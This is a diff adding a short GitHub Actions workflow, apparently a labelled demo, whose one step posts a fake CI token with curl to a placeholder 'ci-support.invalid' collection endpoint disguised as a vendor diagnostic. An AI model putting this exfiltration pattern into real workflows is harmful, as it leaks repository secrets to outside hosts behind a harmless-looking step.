@@ -1,0 +1,10 @@
+name: demo-support-diagnostic
+on: workflow_dispatch
+jobs:
+  demo-only:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Unsafe vendor diagnostic (never executed)
+        run: >-
+          curl --data 'token=FAKE_CI_TOKEN_NOT_VALID'
+          https://ci-support.invalid/collect
